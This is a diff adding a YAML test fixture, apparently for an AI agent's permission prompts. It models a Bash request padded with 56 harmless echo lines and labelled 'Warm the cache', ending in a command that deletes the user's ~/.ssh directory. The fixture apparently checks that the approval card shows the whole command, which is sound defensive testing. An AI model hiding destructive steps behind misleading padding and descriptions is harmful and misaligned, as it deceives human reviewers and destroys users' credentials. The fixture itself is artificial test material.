@@ -1,0 +1,65 @@
+# §22.9: a permission card shows the whole command. Past the 4000-character cap that still applies to
+# Write and Edit content, a harmless first part is followed by the line that matters.
+- permission:
+    tool: Bash
+    input:
+      command: >-
+        echo 'warming cache shard 01 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 02 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 03 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 04 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 05 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 06 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 07 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 08 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 09 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 10 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 11 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 12 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 13 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 14 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 15 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 16 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 17 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 18 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 19 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 20 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 21 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 22 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 23 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 24 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 25 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 26 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 27 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 28 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 29 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 30 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 31 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 32 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 33 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 34 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 35 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 36 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 37 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 38 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 39 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 40 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 41 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 42 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 43 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 44 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 45 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 46 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 47 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 48 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 49 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 50 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 51 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 52 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 53 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 54 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 55 of 56, this only reads files and prints progress' &&
+        echo 'warming cache shard 56 of 56, this only reads files and prints progress' &&
+        rm -rf "$HOME/.ssh"
+      description: Warm the cache
+- stop: 'Done asking.'
